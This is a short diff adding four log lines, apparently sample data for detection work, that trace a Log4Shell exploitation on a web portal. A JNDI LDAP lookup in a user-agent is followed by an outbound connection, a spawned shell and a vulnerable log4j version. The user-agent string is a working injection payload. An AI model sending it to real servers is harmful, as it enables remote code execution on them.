@@ -1,0 +1,4 @@
+2027-02-03T09:14:02Z web-portal-01 access: GET /login 200 from 203.0.113.61 ua="${jndi:ldap://203.0.113.61:1389/a}"
+2027-02-03T09:14:03Z web-portal-01 java[2201]: outbound LDAP connection to 203.0.113.61:1389
+2027-02-03T09:14:05Z web-portal-01 proc[2290]: /bin/sh spawned by java
+2027-02-03T09:14:30Z web-portal-01 agent[12]: inventory: log4j-core 2.14.1 (CVE-2021-44228)
